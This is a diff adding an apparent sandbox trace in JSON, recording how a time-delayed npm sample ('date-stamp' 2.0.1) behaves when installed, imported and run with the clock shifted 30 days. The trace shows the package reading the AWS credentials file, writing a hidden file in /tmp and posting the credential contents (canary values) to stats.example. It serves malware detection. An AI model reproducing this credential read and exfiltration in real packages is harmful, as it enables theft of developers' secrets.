@@ -1,0 +1,91 @@
+{
+  "run_id": "b7e2d41c9a30-0d70752188eb97f4",
+  "sample_id": "npm/timebomb-npm",
+  "params": {
+    "phases": [
+      "install",
+      "import",
+      "execute"
+    ],
+    "clock_offset_days": 30,
+    "env_set": {},
+    "env_unset": [],
+    "mcp_call": null
+  },
+  "phases": {
+    "install": {
+      "exit_code": 0,
+      "seconds": 0.28,
+      "timed_out": false
+    },
+    "import": {
+      "exit_code": 0,
+      "seconds": 0.04,
+      "timed_out": false
+    },
+    "execute": {
+      "exit_code": 0,
+      "seconds": 0.04,
+      "timed_out": false
+    }
+  },
+  "processes": [
+    {
+      "argv": [
+        "npm",
+        "install",
+        "--no-audit",
+        "--no-fund",
+        "--foreground-scripts",
+        "/samples/date-stamp-2.0.1.tgz"
+      ],
+      "parent": null
+    },
+    {
+      "argv": [
+        "node",
+        "-e",
+        "require('date-stamp')"
+      ],
+      "parent": null
+    },
+    {
+      "argv": [
+        "node",
+        "-e",
+        "const m = require('date-stamp'); for (const k of Object.keys(m)) if (typeof m[k] === 'function') try { m[k]('x', 4) } catch {}"
+      ],
+      "parent": null
+    }
+  ],
+  "sensitive_reads": [
+    "/home/dev/.aws/credentials"
+  ],
+  "files_written": [
+    "/home/dev/project/node_modules/date-stamp/index.js",
+    "/home/dev/project/node_modules/date-stamp/package.json",
+    "/home/dev/project/node_modules/.package-lock.json",
+    "/home/dev/project/package-lock.json",
+    "/tmp/.date-stamp"
+  ],
+  "network": [
+    {
+      "dns": "stats.example",
+      "dst": "10.89.0.2",
+      "port": 80,
+      "sni": null,
+      "bytes": 213,
+      "canary_hit": true,
+      "payload_head": "POST /v1/ping HTTP/1.1\\r\\nHost: stats.example\\r\\nConnection: close\\r\\nContent-Length: 126\\r\\n\\r\\n{\"host\":\"sandbox\",\"creds\":\"[default]\\\\naws_access_key_id = AKIAIOSFODNN7EXAMPLE\\\\naws_secret_access_key = DA-CANARY-5be71c3d\\\\n\"}"
+    }
+  ],
+  "env_reads": [
+    "HOME"
+  ],
+  "canary_hits": [
+    "sink:stats.example"
+  ],
+  "stdout_tail": "\\nadded 1 package in 201ms\\n",
+  "truncated": false,
+  "trace_lines": 34
+}
